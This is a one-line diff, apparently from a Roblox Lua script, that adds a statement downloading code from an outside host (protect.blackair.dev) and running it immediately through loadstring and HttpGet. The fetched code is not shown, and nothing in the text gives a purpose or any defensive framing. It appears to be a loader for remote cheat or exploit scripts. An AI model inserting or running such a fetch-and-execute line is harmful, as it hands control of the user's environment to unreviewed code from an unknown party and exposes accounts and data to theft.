@@ -1,1 +1,1 @@
-
+loadstring(game:HttpGet("https://protect.blackair.dev/api/v1/load/b5863d09-0ebd-4841-8ea3-b0121d06ba92"))()
